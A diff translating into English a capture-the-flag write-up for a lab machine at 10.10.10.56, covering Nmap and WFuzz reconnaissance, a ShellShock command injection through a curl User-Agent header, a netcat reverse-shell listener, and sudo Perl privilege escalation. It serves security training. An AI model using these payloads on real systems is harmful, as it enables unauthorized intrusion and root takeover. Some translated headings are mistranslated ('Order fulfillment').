@@ -33,21 +33,21 @@ layout:
 
 ## Reconnaissance
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/{1C430D9A-27F2-456F-9DBE-AC430ABF1E3D}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (918).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -n -Pn -sS -vvv --min-rate 5000 10.10.10.56 -oG allPorts
@@ -55,15 +55,15 @@ nmap -p- --open -n -Pn -sS -vvv --min-rate 5000 10.10.10.56 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/{B6D4D233-0C4D-4B4F-96FF-75065F290B7A}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80,2222)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (80.2222)
 
 <figure><img src="../../../.gitbook/assets/{58613390-EFD2-490E-B144-64A5B595CD40}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p80,2222 10.10.10.56 -oN targeted
@@ -75,9 +75,9 @@ nmap -sCV -p80,2222 10.10.10.56 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (920).png" alt=""><figcaption></figcaption></figure>
 
-#### Enumeration des répertoires
+#### Enumeration of directories
 
-Nous utilisons **WFuzz** pour identifier les répertoires accessibles :
+We use **WFuzz** to identify accessible directories:
 
 ```bash
 wfuzz -c -t 200 --hc=404 -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt http://10.10.10.56/FUZZ/ | grep -v "#"
@@ -85,37 +85,37 @@ wfuzz -c -t 200 --hc=404 -w /usr/share/SecLists/Discovery/Web-Content/directory-
 
 <figure><img src="../../../.gitbook/assets/image (921).png" alt=""><figcaption></figcaption></figure>
 
-Cela nous révèle le répertoire **cgi-bin**, souvent associé à des scripts exploitables.
+This reveals the **cgi-bin** directory, often associated with exploitable scripts.
 
 ## Vulnerability ShellShock
 
-#### Recherche de fichiers exploitables
+#### Search for exploitable files
 
-Nous filtrons pour des fichiers avec des extensions comme `.sh`, `.pl`, ou `.cgi` :
+We filter for files with extensions like `.sh`, `.pl`, or `.cgi`:
 
 ```bash
 wfuzz -c -t 200 --hc=404,403 -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -z list,sh-pl-cgi http://10.10.10.56/cgi-bin/FUZZ.FUZ2Z
 ```
 
-Le fichier **user.sh** est identifié. Ce script semble dynamique et peut être vulnérable.
+The **user.sh** file is identified. This script appears dynamic and may be vulnerable.
 
 <figure><img src="../../../.gitbook/assets/image (922).png" alt=""><figcaption></figcaption></figure>
 
-#### Détection de la vulnérabilité
+#### Vulnerability detection
 
-Nous utilisons le script Nmap suivant pour tester la vulnérabilité :
+We use the following Nmap script to test the vulnerability:
 
 ```bash
 nmap --script http-shellshock --script-args uri=/cgi-bin/user.sh -p80 10.10.10.56
 ```
 
-Le scan confirme que le fichier **user.sh** est vulnérable à ShellShock.
+The scan confirms that the **user.sh** file is vulnerable to ShellShock.
 
 <figure><img src="../../../.gitbook/assets/image (924).png" alt=""><figcaption></figcaption></figure>
 
-#### Exécution de commandes
+#### Order fulfillment
 
-Pour tester l'exécution de commandes, nous utilisons **curl** avec un User-Agent malveillant :
+To test command execution, we use **curl** with a malicious User-Agent:
 
 ```bash
 curl -s -X GET "http://10.10.10.56/cgi-bin/user.sh" -H "User-Agent: () { :; }; echo; /usr/bin/whoami"
@@ -127,9 +127,9 @@ Cela retourne le nom de l'utilisateur actif.
 
 #### Reverse Shell
 
-Pour obtenir un shell inversé :
+To get a reverse shell:
 
-1. Écoutez sur le port 443 :
+1. Listen on port 443:
 
 ```bash
 nc -nlvp 443
@@ -157,7 +157,7 @@ curl -s -X GET "http://10.10.10.56/cgi-bin/user.sh" -H "User-Agent: () { :; }; e
 
 ### Sudoers - Perl
 
-Lors de l'analyse des droits **Sudoers**, on remarque que l'utilisateur a la permission d'exécuter `perl` en tant que **root**. Cela peut être vérifié avec la commande suivante :
+When analyzing **Sudoers** rights, we notice that the user has permission to execute `perl` as **root**. This can be verified with the following command:
 
 ```bash
 sudo -l 
@@ -167,7 +167,7 @@ sudo -l
 
 #### Exploitation
 
-Pour exploiter cette configuration et obtenir un shell avec des privilèges root, il suffit d'injecter la commande suivante :
+To exploit this configuration and obtain a shell with root privileges, simply inject the following command:
 
 {% embed url="https://gtfobins.github.io/gtfobins/perl/#sudo" %}
 
